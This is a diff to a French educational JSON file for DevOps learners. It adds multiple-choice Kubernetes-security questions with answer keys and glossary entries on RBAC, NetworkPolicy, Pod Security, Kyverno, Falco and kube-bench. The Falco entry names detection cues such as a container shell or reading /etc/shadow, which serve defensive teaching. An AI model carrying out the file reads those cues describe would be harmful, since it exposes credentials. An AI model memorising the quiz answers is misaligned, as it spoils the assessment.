+          "id": "d",
+          "texte": "Trivy dans le pipeline, Kyverno à l'admission, Falco à l'exécution"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Chaque outil agit à son moment : scanner avant, refuser à l'entrée, détecter pendant. Ils se complètent.",
+      "explication_erreur": "Falco a besoin de conteneurs qui tournent, et attendre l'exécution laisse passer des problèmes faciles à bloquer avant.",
+      "termes_lexique": [
+        "scan-vulnerabilites",
+        "kyverno",
+        "falco"
+      ]
+    },
+    {
+      "id": "q-k8ssec-016",
+      "module_id": "kubernetes",
+      "sous_module_id": "k8s-securite",
+      "difficulte": "avance",
+      "enonce": "Pourquoi Kyverno doit-il vérifier la signature des images en plus du scan Trivy ?",
+      "extrait": {
+        "langage": "yaml",
+        "code": "verifyImages:\n  - imageReferences: [\"registry.gitlab.com/equipe/*\"]\n    attestors:\n      - entries:\n          - keys: { publicKeys: \"-----BEGIN PUBLIC KEY-----…\" }"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Pour garantir que l'image vient bien de ton pipeline et n'a pas été remplacée, ce qu'un scan ne prouve pas"
+        },
+        {
+          "id": "b",
+          "texte": "Pour accélérer le pull"
+        },
+        {
+          "id": "c",
+          "texte": "Pour remplacer le scan de vulnérabilités"
+        },
+        {
+          "id": "d",
+          "texte": "Pour chiffrer l'image"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "Le scan dit si l'image contient des failles connues ; la signature dit qui l'a produite. Les deux protègent la chaîne d'approvisionnement.",
+      "explication_erreur": "La signature n'accélère ni ne chiffre rien, et ne remplace pas le scan.",
+      "termes_lexique": [
+        "kyverno",
+        "registre"
+      ]
     }
   ],
   "lexique": [
@@ -33577,6 +36096,96 @@
         "oidc",
         "variable-ci"
       ]
+    },
+    {
+      "id": "rbac",
+      "terme": "RBAC Kubernetes",
+      "en_bref": "Le RBAC décide qui peut faire quoi dans le cluster : un Role liste des actions, un RoleBinding les donne à quelqu'un.",
+      "analogie": "Un badge qui n'ouvre que les portes de ton étage.",
+      "categorie": "Kubernetes",
+      "module_id": "kubernetes",
+      "definition": "Role-Based Access Control. Un Role (ou ClusterRole pour tout le cluster) liste des verbes (get, list, create, delete…) sur des ressources. Un RoleBinding (ou ClusterRoleBinding) attribue ce rôle à un utilisateur, un groupe ou un ServiceAccount.",
+      "role_cicd": "Le compte de service utilisé par le pipeline ou par Argo CD ne reçoit que les droits sur ses namespaces, jamais cluster-admin.",
+      "exemple": "kubectl auth can-i delete pods -n prod --as system:serviceaccount:ci:deployer",
+      "voir_aussi": [
+        "moindre-privilege",
+        "kubectl"
+      ]
+    },
+    {
+      "id": "networkpolicy",
+      "terme": "NetworkPolicy",
+      "en_bref": "Une NetworkPolicy dit quels pods ont le droit de parler à quels autres pods.",
+      "analogie": "Un pare-feu posé devant chaque pod.",
+      "categorie": "Kubernetes",
+      "module_id": "kubernetes",
+      "definition": "Objet Kubernetes qui sélectionne des pods par label et liste le trafic entrant (ingress) et sortant (egress) autorisé. Sans politique, tout est ouvert ; dès qu'une politique sélectionne un pod, seul ce qu'elle autorise passe. Il faut un plugin réseau qui l'applique (Cilium, Calico).",
+      "role_cicd": "Les NetworkPolicy sont versionnées avec l'application et déployées par le pipeline ou Argo CD, comme le reste des manifestes.",
+      "exemple": "podSelector: { matchLabels: { app: db } }\ningress:\n  - from: [{ podSelector: { matchLabels: { app: api } } }]",
+      "voir_aussi": [
+        "pare-feu",
+        "service-k8s"
+      ]
+    },
+    {
+      "id": "pod-security",
+      "terme": "Pod Security",
+      "en_bref": "Pod Security fixe ce qu'un pod a le droit de faire : tourner en root, avoir des capabilities, monter des dossiers de l'hôte.",
+      "analogie": "Le règlement intérieur que chaque conteneur doit signer pour entrer.",
+      "categorie": "Kubernetes",
+      "module_id": "kubernetes",
+      "definition": "Pod Security Admission applique un des trois niveaux des Pod Security Standards (privileged, baseline, restricted) à un namespace grâce au label pod-security.kubernetes.io/enforce. Le securityContext du pod (runAsNonRoot, allowPrivilegeEscalation, capabilities) permet de respecter ces niveaux.",
+      "role_cicd": "Un namespace de production en « restricted » refuse les manifestes non durcis : le déploiement échoue tôt, avant d'exposer quoi que ce soit.",
+      "exemple": "kubectl label ns shop pod-security.kubernetes.io/enforce=restricted",
+      "voir_aussi": [
+        "capabilities",
+        "pod"
+      ]
+    },
+    {
+      "id": "kyverno",
+      "terme": "Kyverno",
+      "en_bref": "Kyverno vérifie chaque ressource envoyée au cluster et refuse celles qui ne respectent pas tes règles.",
+      "analogie": "Le contrôle à l'entrée d'un bâtiment, avec une liste de règles écrites.",
+      "categorie": "Sécurité",
+      "module_id": "kubernetes",
+      "definition": "Moteur de politiques pour Kubernetes, écrit en YAML. Il peut valider (refuser une image :latest ou un pod root), modifier (ajouter un label) ou générer des ressources, et vérifier la signature des images.",
+      "role_cicd": "Les mêmes politiques tournent dans le pipeline (kyverno apply) et dans le cluster : une erreur est signalée dès la merge request.",
+      "exemple": "kyverno apply politiques/ --resource deployment.yaml",
+      "voir_aussi": [
+        "pod-security",
+        "gitops"
+      ]
+    },
+    {
+      "id": "falco",
+      "terme": "Falco",
+      "en_bref": "Falco surveille ce que font les conteneurs pendant qu'ils tournent et alerte sur les comportements suspects.",
+      "analogie": "Une caméra de surveillance avec des règles : « alerte si quelqu'un ouvre ce coffre ».",
+      "categorie": "Sécurité",
+      "module_id": "kubernetes",
+      "definition": "Outil de détection à l'exécution de la CNCF. Il observe les appels système (via eBPF) et compare à des règles : shell lancé dans un conteneur, lecture de /etc/shadow, connexion sortante inattendue.",
+      "role_cicd": "Il ne bloque pas le déploiement : il complète les contrôles du pipeline en surveillant ce qui se passe une fois en production.",
+      "exemple": "Warning Terminal shell in container (user=root container=api-7d9f shell=sh)",
+      "voir_aussi": [
+        "incident",
+        "alerte"
+      ]
+    },
+    {
+      "id": "kube-bench",
+      "terme": "kube-bench et Kubescape",
+      "en_bref": "kube-bench et Kubescape auditent la configuration d'un cluster et listent ce qui n'est pas conforme.",
+      "analogie": "Un contrôle technique du cluster, point par point.",
+      "categorie": "Sécurité",
+      "module_id": "kubernetes",
+      "definition": "kube-bench vérifie les nœuds et le plan de contrôle selon le benchmark CIS (droits des fichiers, options de l'API server). Kubescape analyse aussi les manifestes et le cluster selon plusieurs référentiels (NSA, MITRE) et donne un score.",
+      "role_cicd": "Kubescape peut scanner les manifestes dans le pipeline ; kube-bench tourne en Job dans le cluster, à intervalles réguliers.",
+      "exemple": "[FAIL] 1.2.1 Ensure that the --anonymous-auth argument is set to false",
+      "voir_aussi": [
+        "scan-vulnerabilites",
+        "kubernetes"
+      ]
     }
   ],
   "objectifs": {
@@ -33652,7 +36261,8 @@
           "k8s-gitops",
           "culture-mesure",
           "culture-principes",
-          "cicd-secrets"
+          "cicd-secrets",
+          "k8s-securite"
         ]
       },
       {
@@ -33683,7 +36293,8 @@
           "obs-prometheus",
           "cicd-gitlab",
           "res-tls-proxy",
-          "cicd-secrets"
+          "cicd-secrets",
+          "k8s-securite"
         ]
       },
       {
@@ -33713,7 +36324,8 @@
           "scr-python",
           "cloud-notions",
           "res-tls-proxy",
-          "linux-securite"
+          "linux-securite",
+          "k8s-securite"
         ]
       }
     ]
